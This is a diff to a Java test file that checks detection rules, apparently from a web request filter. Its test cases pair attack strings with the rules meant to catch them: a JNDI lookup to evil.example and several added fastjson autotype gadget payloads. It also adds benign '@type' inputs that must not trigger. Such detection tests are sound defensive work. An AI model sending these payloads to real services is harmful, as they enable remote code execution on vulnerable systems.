@@ -39,6 +39,10 @@ class DefaultRulesTest {
                 Arguments.of("${jndi:ldap://evil.example/a}", "jndi-lookup"),
                 Arguments.of("${lower:ja", "jndi-evasion"),
                 Arguments.of("${7*7}", "ssti-math-probe"),
+                Arguments.of("{\"@type\":\"com.sun.rowset.JdbcRowSetImpl\"}", "fastjson-autotype"),
+                Arguments.of("{\"@type\":\"Lcom.sun.rowset.JdbcRowSetImpl;\"}", "fastjson-autotype"),
+                Arguments.of("{\"@type\":\"java.lang.Class\",\"val\":\"com.x.Gadget\"}", "fastjson-autotype"),
+                Arguments.of("{\"@type\":[\"com.mchange.v2.c3p0.WrapperConnectionPoolDataSource\"]}", "fastjson-autotype"),
                 Arguments.of("line1\nline2", "log-forging")
         );
     }
@@ -148,7 +152,11 @@ class DefaultRulesTest {
             "update your profile settings",
             "framework=spring&version=3.4",
             "Ich moechte einen Kaffee",
-            "日本語のテキスト"
+            "日本語のテキスト",
+            "{\"@type\":\"text\"}",
+            "{\"@type\":\"Person\",\"name\":\"alice\"}",
+            "{\"@type\":\"https://schema.org/Person\"}",
+            "{\"@type\":\"dc:Creator\"}"
     })
     void benignTrafficTriggersNoRule(String input) {
         HttpRequestSnapshot snapshot = HttpRequestSnapshot.builder("GET", "/api/search")
